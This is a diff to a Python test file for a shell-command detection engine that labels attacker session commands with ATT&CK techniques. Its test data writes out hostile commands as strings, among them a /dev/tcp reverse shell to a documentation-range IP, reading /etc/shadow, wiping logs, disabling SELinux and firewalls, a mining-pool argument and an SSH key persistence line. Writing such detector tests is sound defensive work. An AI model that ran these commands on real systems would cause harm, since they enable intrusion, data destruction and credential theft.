@@ -26,7 +26,7 @@ POSITIVE = {
     "DET-DEF-001": "history -c", "DET-DEF-002": "rm -rf /var/log/*", "DET-DEF-003": "chattr +i /tmp/a",
     "DET-DEF-004": "iptables -F", "DET-DEF-005": "setenforce 0", "DET-DEF-006": "pkill -9 kdevtmpfs",
     "DET-DEF-007": "mkdir /tmp/.cache-x", "DET-DEF-008": "cp a /tmp/kworker", "DET-DEF-009": "base64 -d a.b64 > a",
-    "DET-DEF-010": "echo " + "QUJD" * 50 + " > a",
+    "DET-DEF-010": "echo " + "QUJD" * 50 + " > a", "DET-DEF-011": "cd /dev/shm",
     "DET-IMP-001": "rm -rf /", "DET-IMP-002": "./x -o stratum+tcp://pool.example:3333",
     "DET-IMP-003": "kill -9 -1",
     "DET-OTH-001": "bash -i >& /dev/tcp/198.51.100.7/4444 0>&1", "DET-OTH-002": "cat /etc/shadow",
@@ -63,6 +63,42 @@ def test_known_false_positive_traps():
     assert "DET-DEF-006" not in ids("kill -9 -1") and "DET-IMP-003" in ids("kill -9 -1")
     assert "DET-DEF-010" not in ids("echo ssh-rsa " + "A" * 300 + " >> ~/.ssh/authorized_keys")
     assert "DET-IMP-001" not in ids("rm -rf /tmp/x") and "DET-IMP-001" in ids("rm -rf /usr")
+    # D-429: asking whether a download tool exists is not a download; using it after asking still is
+    assert "DET-EXE-001" not in ids("which wget") and "DET-EXE-001" not in ids("which wget curl tftp")
+    assert "DET-EXE-001" not in ids("command -v curl") and "DET-EXE-001" in ids("which wget && wget http://198.51.100.7/a")
+    assert "DET-DEF-011" not in ids("ls /dev/shm.bak")
+
+
+# D-429: one example per rule of the live fallback ruleset cdp-rules-v2. The technique rules must give the same label,
+# so the "rules" side of the hybrid view covers everything the fallback knows. Three differences are deliberate
+# (guideline v1.1 and the dataset's conventions) and stay listed here: the technique rules do not count them.
+FALLBACK_EXAMPLES = {
+    "R-PER-001": "crontab -l", "R-PER-002": "mkdir -p ~/.ssh", "R-PER-003": "echo ssh-rsa AAAA >> ~/.ssh/authorized_keys",
+    "R-PER-004": "echo root:x | chpasswd", "R-PER-005": "passwd root", "R-DIS-001": "uname -a", "R-DIS-002": "lscpu",
+    "R-DIS-003": "cat /proc/cpuinfo", "R-DIS-004": "free -m", "R-DIS-005": "nproc", "R-DIS-006": "whoami", "R-DIS-007": "w",
+    "R-DIS-009": "netstat -an", "R-DIS-010": "ps aux", "R-DIS-011": "top", "R-DIS-012": "ls -la",
+    "R-DIS-014": "cat /proc/mounts", "R-DIS-015": "which wget", "R-EXE-001": "chmod +x a", "R-EXE-002": "nohup ./a &",
+    "R-EXE-003": "./a", "R-DEF-001": "chattr +i a", "R-DEF-002": "cd /dev/shm",
+}
+DELIBERATE = {
+    "R-PER-003": "cat ~/.ssh/authorized_keys",        # reading the key store is Discovery (guideline v1.1 section 5)
+    "R-EXE-001": "chmod 600 ~/.ssh/authorized_keys",  # only chmod +x makes something executable
+    "R-EXE-003": "scp -P 22 root@203.0.113.5:/etc/passwd ./loot",   # ./ as an argument runs nothing
+}
+
+
+def test_technique_rules_cover_every_fallback_rule():
+    from ai_core.orchestrator.fallback_rules import RuleEngineV2
+    from ai_core.sessions.fullsession import build_full_session
+    eng = RuleEngineV2()
+    assert {r.rule_id for r in eng.rules} == set(FALLBACK_EXAMPLES)
+    for rid, cmd in FALLBACK_EXAMPLES.items():
+        fallback = {e.rule_id: e.label for e in eng.evaluate(build_full_session([cmd]))}
+        assert rid in fallback, (rid, cmd)                           # the example really is that fallback rule
+        assert fallback[rid] in E.detect([cmd])["labels"], (rid, cmd)
+    for rid, cmd in DELIBERATE.items():
+        fallback = {e.rule_id: e.label for e in eng.evaluate(build_full_session([cmd]))}
+        assert rid in fallback and fallback[rid] not in E.detect([cmd])["labels"], (rid, cmd)
 
 
 def test_result_shape_order_and_no_command_text():
@@ -149,3 +185,25 @@ def test_the_agent_and_the_decision_path_never_import_detection():
                 "safety_guard"):
         for p in (ROOT / pkg).rglob("*.py"):
             assert not any("detection" in m for m in _imports(p)), p
+
+
+def test_labels_at_cuts_after_the_nth_non_empty_command():
+    """D-428: a classification's command_count skips empty lines; the stored command list keeps them."""
+    cmds = ["uname -a", "", "history -c", "wget http://198.51.100.7/a"]
+    found = E.detect(cmds)
+    assert E.labels_at(found, cmds, 1) == ["Discovery"]
+    assert E.labels_at(found, cmds, 2) == ["Defense Evasion", "Discovery"]
+    assert E.labels_at(found, cmds, 3) == E.labels_at(found, cmds, 99) == found["labels"]
+    assert E.labels_at(found, cmds, 0) == [] and E.labels_at(found, cmds, None) == found["labels"]
+    for n in range(4):
+        assert E.labels_at(found, cmds, n) == E.detect([c for c in cmds if c][:n])["labels"]
+
+
+def test_shared_technique_ids_get_one_neutral_name():
+    """D-428: the overview groups by technique ID; a rule's own case must not name the others' commands."""
+    names = E.technique_names()
+    assert names["T1053.003"] == "Scheduled Task/Job: Cron" and names["T1059.004"] == "Unix Shell"
+    assert names["T1027"] == "Obfuscated Files or Information" and names["T1562.001"] == "Impair Defenses"
+    assert names["T1082"] == "System Information Discovery"                       # an ID used by one rule keeps its name
+    assert names["T1021.004"] == "Remote Services: SSH (lateral movement)"
+    assert set(names) == {r.technique for r in CAT.rules}
